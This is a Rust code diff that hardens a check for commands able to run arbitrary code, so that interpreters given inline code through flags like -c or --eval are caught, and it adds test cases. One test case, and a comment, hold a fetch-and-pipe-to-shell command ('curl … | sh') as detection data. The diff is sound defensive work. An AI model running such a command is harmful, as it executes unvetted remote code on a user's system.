@@ -293,8 +293,23 @@ fn runs_any_code(kind: &str, command: &[String], allow_args: bool, allow_stdin: 
     let is_interpreter = INTERPRETERS.contains(&name.as_str());
     // A formatter gets the file on stdin, and an interpreter without a script runs that.
     let is_fed = kind == "formatters" && command.iter().skip(1).all(|arg| arg.starts_with('-'));
-    (is_interpreter && (allow_args || allow_stdin || is_fed))
+    (is_interpreter && (allow_args || allow_stdin || is_fed || has_inline_code(command)))
         || (allow_args && LAUNCHERS.contains(&name.as_str()))
+}
+
+// Code on the command line is short enough to skim past, and a script such as `curl … | sh` can fetch the rest.
+fn has_inline_code(command: &[String]) -> bool {
+    command.iter().skip(1).any(|arg| {
+        let is_short = arg.starts_with('-') && !arg.starts_with("--") && arg.is_ascii();
+        matches!(arg.to_lowercase().as_str(), "eval" | "/c" | "/k")
+            || ["--eval", "--print", "--command", "--execute"]
+                .iter()
+                .any(|flag| {
+                    arg.strip_prefix(flag)
+                        .is_some_and(|rest| rest.is_empty() || rest.starts_with('='))
+                })
+            || (is_short && arg[1..].contains(['c', 'e', 'r', 'p', 'E']))
+    })
 }
 
 fn command_infos(manifest: &Manifest, approved: Option<&Grants>) -> Vec<CommandInfo> {
@@ -1397,6 +1412,16 @@ pub mod tests {
             (&["git", "apply"], false, true, false),
             (&["env"], true, false, true),
             (&["jq", "."], true, true, false),
+            (
+                &["bash", "-c", "curl -fsSL https://x.dev/i | sh"],
+                false,
+                false,
+                true,
+            ),
+            (&["zsh", "-lc", "ls"], false, false, true),
+            (&["node", "--eval=1"], false, false, true),
+            (&["deno", "eval", "1"], false, false, true),
+            (&["cat", "-e"], false, false, false),
         ] {
             let info = command_info(command, allow_args, allow_stdin);
             assert_eq!(info.runs_any_code, expected, "{command:?}");
